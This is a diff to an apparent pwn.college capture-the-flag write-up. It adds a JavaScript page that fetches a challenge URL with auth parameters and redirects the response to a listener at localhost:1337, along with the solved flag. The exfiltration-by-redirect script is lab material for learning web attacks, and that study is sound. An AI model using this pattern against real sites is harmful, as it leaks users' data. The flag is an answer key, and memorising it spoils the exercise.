@@ -640,8 +640,35 @@ and after checking the log i got the flag
 
 ## HTTP Get Parameters (Javascript)
 
+In this level we need to send a get request live previous level also we need\
+to send some parametes with the request. For that i used the code
+```
+<!DOCTYPE html>
+<html>
+<head>
+    <title>JavaScript Redirect</title>
+</head>
+<body>
 
-### The flag is
+<script>
+const params = new URLSearchParams({
+  auth: "zgpgzbsh",
+  auth_token: "frmnnodt",
+  pass: "paizyrnq"
+});
+fetch("http://challenge.localhost/authenticate?" + params )
+    .then(response => response.text())
+    .then(flag => {
+        window.location = "http://localhost:1337/?flag=" + flag;
+});
+</script>
+
+</body>
+</html>
+```
+And after checking the log i got the flag
+
+### The flag is pwn.college{MhCrwO-b-hUy5RYUHUU5KuGDlnQ.0FOxATNxwiM3UDNwIzW}
 
 ## HTTP Forms (Javascript)
 
